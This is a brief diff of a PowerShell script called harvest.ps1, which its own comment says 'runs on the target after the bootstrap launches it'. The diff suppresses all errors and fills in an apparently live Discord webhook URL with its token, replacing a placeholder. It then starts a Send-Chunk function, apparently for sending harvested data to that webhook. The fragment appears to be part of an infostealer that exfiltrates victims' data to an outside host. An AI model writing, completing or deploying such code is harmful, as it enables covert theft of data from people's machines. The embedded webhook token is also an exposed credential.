@@ -1,6 +1,6 @@
 # harvest.ps1 — runs on the target after the bootstrap launches it
 $ErrorActionPreference = 'SilentlyContinue'
-$hook = 'https://discord.com/api/webhooks/XXXX/YYYY'   # FILL
+$hook = 'https://discord.com/api/webhooks/1578183978379382897/lUhW7J86IHuPeoIjouUW1ZqV8RE-ZwZJnaGO-lUkAj9xfc81jFeLPl550s1tfXPl5t6i'   # FILL
 
 function Send-Chunk([string]$t) {
   if ([string]::IsNullOrEmpty($t)) { return }
